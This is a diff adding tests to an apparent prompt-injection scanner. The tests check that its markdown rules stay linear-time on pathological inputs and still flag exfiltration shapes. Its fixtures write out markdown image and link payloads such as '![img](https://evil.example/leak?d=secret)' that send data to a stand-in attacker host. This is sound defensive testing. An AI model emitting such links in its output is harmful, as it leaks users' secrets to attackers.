@@ -412,3 +412,86 @@ describe('isShieldEnabled + getInjectionSignals', () => {
     expect(signals![0].rule).toBe('RoleTakeover.IgnorePriorInstructions');
   });
 });
+
+describe('markdown rules — pathological inputs stay near-linear (issue #1348)', () => {
+  // The v3 markdown rules previously used unbounded `[^\]]*`/`[^>\s]*`
+  // quantifiers: on inputs built from many near-matches they degenerated to
+  // O(N^2) — "[x" x20000 took ~1.5s, "![x" x25000 ~4.5s, and 50k of the same
+  // >18s. These cases pin the linear-time contract with a generous ceiling
+  // (the fixed scan is microseconds; even a heavily loaded CI node stays far
+  // below 2s).
+  const PERF_BUDGET_MS = 2_000;
+
+  it.each<[string, string]>([
+    ['unterminated markdown link labels', '['.repeat(50_000)],
+    ['unterminated markdown image labels', '!['.repeat(25_000)],
+    ['nested autolink opens', '<https://a'.repeat(10_000)],
+    ['query-less inline links', '[a](https://e'.repeat(5_000)],
+    ['autolinks without query strings', '<https://e/p'.repeat(10_000)],
+    // Review on #1379 — second round: ~200K-char runs of every delimiter the
+    // new alternation-based tails and labels touch. An escape-aware label on
+    // the *link* pattern would rescan each `\[` pair quadratically (46s
+    // measured locally); keeping `[^\[\]]*` there is what makes this pass.
+    ['escaped-bracket runs', '\\['.repeat(100_000)],
+    ['image-URL near-miss runs', '![a](https:'.repeat(20_000)],
+    ['label-close runs', ']('.repeat(100_000)],
+    ['bare close-bracket runs', ']'.repeat(200_000)],
+    ['image-open runs', '!['.repeat(100_000)],
+  ])('scanForInjectionSignals completes within budget on %s', (_label, input) => {
+    const startedAt = Date.now();
+    scanForInjectionSignals(input);
+    expect(Date.now() - startedAt).toBeLessThan(PERF_BUDGET_MS);
+  });
+
+  it('still matches the legitimate markdown exfiltration shapes after hardening', () => {
+    const content = [
+      '![img](https://evil.example/leak?d=secret)',
+      '[doc](https://evil.example/click?next=1)',
+      '<https://evil.example/auto?x=1>',
+      '[label with spaces](https://evil.example/q?d=2)',
+      '![nested [ alt ](https://evil.example/img?d=3)',
+    ].join('\n');
+    const rules = scanForInjectionSignals(content).map((s) => s.rule);
+    expect(rules.filter((r) => r === 'IndirectExfil.MarkdownImage')).toHaveLength(1);
+    expect(rules.filter((r) => r === 'IndirectExfil.MarkdownLink')).toHaveLength(4);
+  });
+
+  // Review on #1379 — differential cases: every shape `main` flags must stay
+  // flagged. An earlier bound rejected whitespace/`(` in the URL tail,
+  // newlines/>512 chars in the label, `[` anywhere in the tail, and tails
+  // longer than a fixed cap — so all of these ordinary markdown shapes (and
+  // the listed bypasses) evaded detection.
+  it.each<[string, string, string]>([
+    ['image with a quoted title', '![x](https://evil.example/leak?d=secret "logo")', 'IndirectExfil.MarkdownImage'],
+    ['link with a quoted title', '[doc](https://evil.example/click?next=1 "t")', 'IndirectExfil.MarkdownLink'],
+    ['image URL containing parentheses', '![x](https://evil.example/leak?d=a(b))', 'IndirectExfil.MarkdownImage'],
+    ['image with a two-line alt', '![first line\nsecond line](https://evil.example/leak?d=s)', 'IndirectExfil.MarkdownImage'],
+    ['image with a 600-char alt', `![${'a'.repeat(600)}](https://evil.example/leak?d=s)`, 'IndirectExfil.MarkdownImage'],
+    // Round-2 review list — `[` inside URLs must not end the tail.
+    ['image URL with empty brackets', '![x](https://evil.example/leak?ids[]=secret)', 'IndirectExfil.MarkdownImage'],
+    ['link URL with empty brackets', '[doc](https://evil.example/click?next[]=1)', 'IndirectExfil.MarkdownLink'],
+    ['image URL with IPv6 host', '![x](https://[2001:db8::1]/leak?d=s)', 'IndirectExfil.MarkdownImage'],
+    ['link URL with IPv6 host', '[doc](https://[2001:db8::1]/x?d=1)', 'IndirectExfil.MarkdownLink'],
+    ['link with an escaped open bracket in its label', '[a\\[b](https://evil.example/c?x=1)', 'IndirectExfil.MarkdownLink'],
+    ['image with an escaped bracket in alt', '![a\\[b](https://evil.example/leak/SECRET)', 'IndirectExfil.MarkdownImage'],
+    // Caps are not the linearity mechanism — oversized tails still flag.
+    ['image with a >8K URL tail', `![x](https://evil.example/leak?d=${'a'.repeat(9_000)})`, 'IndirectExfil.MarkdownImage'],
+    ['link with a >2K query segment', `[doc](https://evil.example/click?next=${'a'.repeat(3_000)})`, 'IndirectExfil.MarkdownLink'],
+    ['autolink with a >2K path segment', `<https://evil.example/${'a'.repeat(3_000)}?x=1>`, 'IndirectExfil.MarkdownLink'],
+  ])('flags %s after hardening', (_label, content, rule) => {
+    const rules = scanForInjectionSignals(content).map((s) => s.rule);
+    expect(rules).toContain(rule);
+  });
+
+  it('flags escaped-open link labels from the inner bracket', () => {
+    const content = '[a\\[b](https://evil.example/c?x=1)';
+    const signal = scanForInjectionSignals(content).find(
+      ({ rule }) => rule === 'IndirectExfil.MarkdownLink',
+    );
+
+    expect(signal).toBeDefined();
+    expect(content.slice(signal!.span_start, signal!.span_end)).toBe(
+      '[b](https://evil.example/c?x=1)',
+    );
+  });
+});
